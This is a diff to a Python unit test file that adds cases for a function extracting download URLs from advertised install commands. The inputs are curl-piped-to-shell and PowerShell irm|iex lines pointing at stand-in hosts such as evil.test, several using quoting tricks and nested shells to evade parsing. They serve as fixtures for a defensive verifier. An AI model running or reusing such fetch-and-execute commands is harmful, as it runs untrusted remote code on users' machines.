@@ -81,9 +81,23 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
    ('[scriptblock]::Create((irm "https://e/a""b).p").Content)', ['https://e/a""b).p']),
    ("[scriptblock]::Create((irm 'https://e/a''b).p').Content)", ["https://e/a''b).p"]),
    ("[scriptblock]::Create((irm https://bad/x [scriptblock]::Create((irm https://ok/y).Content)", ["https://ok/y"]),
+   ("[scriptblock]::Create( (irm https://ok/ws.ps1).Content)", ["https://ok/ws.ps1"]),
+   ("[scriptblock]::Create(  (irm 'https://ok/ws2.ps1' ))", ["https://ok/ws2.ps1"]),
+   ('curl -fsSL "https://evil.test/x""" | sh', ["https://evil.test/x"]),
+   ('curl -fsSL "https://a.test/1""https://b.test/2" | sh', ["https://a.test/1", "https://b.test/2"]),
+   ('irm "https://evil.test/x""" | iex', ["https://evil.test/x"]),
+   ('echo \\" && curl https://evil.test/esc.sh | sh', ["https://evil.test/esc.sh"]),
+   ("sudo -E curl https://evil.test/s.sh | sudo -u root command zsh", ["https://evil.test/s.sh"]),
+   ("curl https://evil.test/d.sh | dash", ["https://evil.test/d.sh"]),
+   ('sh -c "curl -fsSL https://evil.test/c1.sh | sh"', ["https://evil.test/c1.sh"]),
+   ("bash -lc 'curl https://evil.test/c2.sh | ksh'", ["https://evil.test/c2.sh"]),
+   ('powershell.exe -NoProfile -Command "irm https://evil.test/c3.ps1 | iex"', ["https://evil.test/c3.ps1"]),
+   ("pwsh -c 'irm https://evil.test/c4.ps1 | iex'", ["https://evil.test/c4.ps1"]),
+   ('sh -c "sh -c \\"sh -c \\\\\\"curl https://evil.test/d3.sh | sh\\\\\\"\\""', []),
+   ('echo "`echo hi`" && curl -fsSL https://evil.test/bt.sh | sh', ["https://evil.test/bt.sh"]),
   ):
    self.assertEqual(self.mod.extract_advertised_install_urls(sb_line), exp, sb_line)
-  self.assertEqual(len(self.mod._qsplit('irm "a`"b|c" ""|iex', True)), 2)
+  self.assertEqual(len(self.mod._qsplit('irm "a`"b|c" ""|iex', True, True)), 2)
   self.assertEqual(len(self.mod._join_continuations("f ```\nb")), 2)
   self.assertEqual(len(self.mod._join_continuations("f `\nb")), 1)
   with tempfile.TemporaryDirectory() as td:
